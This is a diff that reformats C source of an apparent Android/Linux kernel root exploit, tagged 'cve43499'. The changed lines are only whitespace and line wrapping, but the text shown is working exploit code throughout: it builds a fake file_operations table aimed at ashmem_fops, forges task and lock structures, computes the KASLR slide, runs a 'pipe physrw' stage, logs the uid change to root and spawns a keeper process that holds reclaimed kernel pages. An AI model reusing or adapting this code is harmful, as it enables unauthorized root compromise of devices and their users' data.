@@ -35,18 +35,18 @@ static void build_exp_buffer_fops(uint64_t *buf) {
    *   &ashmem_fops is 8-aligned ⇒ *target = fake_fops exactly.
    * Collateral: __rb_change_child stores `target` into fake_fops+0x08
    * (the .llseek slot) — repaired by repair_fake_fops_llseek(). */
-  buf[EXP_W_TREE_PC]       = fake_fops;
-  buf[EXP_W_TREE_RIGHT]    = 0;
-  buf[EXP_W_TREE_LEFT]     = kaslr_image_addr(ASHMEM_MISC_FOPS);
+  buf[EXP_W_TREE_PC] = fake_fops;
+  buf[EXP_W_TREE_RIGHT] = 0;
+  buf[EXP_W_TREE_LEFT] = kaslr_image_addr(ASHMEM_MISC_FOPS);
 
-  buf[EXP_W_PI_TREE_PC]    = 0;
+  buf[EXP_W_PI_TREE_PC] = 0;
   buf[EXP_W_PI_TREE_RIGHT] = 0;
-  buf[EXP_W_PI_TREE_LEFT]  = 0;
+  buf[EXP_W_PI_TREE_LEFT] = 0;
 
-  buf[EXP_W_TASK]          = fake_task;
-  buf[EXP_W_LOCK]          = fake_lock;
-  buf[EXP_W_PI_PRIO]       = 0;  /* overwritten with task->prio by the walk */
-  buf[EXP_W_PI_DEADLINE]   = 0;
+  buf[EXP_W_TASK] = fake_task;
+  buf[EXP_W_LOCK] = fake_lock;
+  buf[EXP_W_PI_PRIO] = 0; /* overwritten with task->prio by the walk */
+  buf[EXP_W_PI_DEADLINE] = 0;
 
   pr_info("exp64 payload fake_fops=%016llx fake_lock=%016llx write_target=%016llx\n",
           (unsigned long long)fake_fops, (unsigned long long)fake_lock,
@@ -143,8 +143,7 @@ static pid_t spawn_allocation_keeper(void) {
   syscall(SYS_prctl, PR_SET_NAME, "cve43499-hold", 0, 0, 0);
   syscall(SYS_setsid);
 
-  int null_fd = (int)syscall(
-      SYS_openat, AT_FDCWD, "/dev/null", O_RDWR | O_CLOEXEC, 0);
+  int null_fd = (int)syscall(SYS_openat, AT_FDCWD, "/dev/null", O_RDWR | O_CLOEXEC, 0);
   if (null_fd >= 0) {
     for (int fd = STDIN_FILENO; fd <= STDERR_FILENO; fd++) {
       if (null_fd != fd) {
@@ -161,8 +160,8 @@ static pid_t spawn_allocation_keeper(void) {
   }
 
   struct timespec hold = {
-    .tv_sec = 86400,
-    .tv_nsec = 0,
+      .tv_sec = 86400,
+      .tv_nsec = 0,
   };
   for (;;) {
     syscall(SYS_nanosleep, &hold, NULL);
@@ -181,8 +180,8 @@ int run_exploit(int argc, char **argv) {
       pid_t c = fork();
       if (c == 0) {
         /* pp[1] = request to parent, pp[0] = ack back. */
-        char *m = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
-                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        char *m =
+            mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
         if (m != MAP_FAILED) {
           snprintf(m, 4096, "child-secret-%d", (int)getpid());
         }
@@ -235,8 +234,8 @@ int run_exploit(int argc, char **argv) {
     return 1;
   }
   if (getenv("SLIDE_ONLY")) {
-    pr_success("slide-only done base=%016zx slide=%016zx p0_offset=%08zx\n",
-               kaslr_base, kaslr_slide, slide_p0_offset);
+    pr_success("slide-only done base=%016zx slide=%016zx p0_offset=%08zx\n", kaslr_base,
+               kaslr_slide, slide_p0_offset);
     return 0;
   }
 
@@ -244,17 +243,17 @@ int run_exploit(int argc, char **argv) {
 
   run_main_route_threads();
 
-  pr_success("pipe-physrw-summary pid=%d done=%d root=%d kaslr=%d base=%016zx slide=%016zx\n",
-             getpid(), atomic_load(&cfi_stage_done), root_child_done,
-             kaslr_done, kaslr_base, kaslr_slide);
-  pr_success("pipe physrw pid=%d done=%d root=%d kaslr=%d uid=%u->%u\n",
-             getpid(), atomic_load(&cfi_stage_done), root_child_done, kaslr_done,
-             root_uid_before, root_uid_after);
+  pr_success(
+      "pipe-physrw-summary pid=%d done=%d root=%d kaslr=%d base=%016zx slide=%016zx\n",
+      getpid(), atomic_load(&cfi_stage_done), root_child_done, kaslr_done, kaslr_base,
+      kaslr_slide);
+  pr_success("pipe physrw pid=%d done=%d root=%d kaslr=%d uid=%u->%u\n", getpid(),
+             atomic_load(&cfi_stage_done), root_child_done, kaslr_done, root_uid_before,
+             root_uid_after);
   int exploit_ok = atomic_load(&cfi_stage_done) && root_child_done;
   if (exploit_ok) {
     pid_t keeper = spawn_allocation_keeper();
-    pr_success("stability keeper pid=%d retaining reclaimed kernel pages\n",
-               keeper);
+    pr_success("stability keeper pid=%d retaining reclaimed kernel pages\n", keeper);
   }
   if (stamp_stage_failed) {
     return 2;
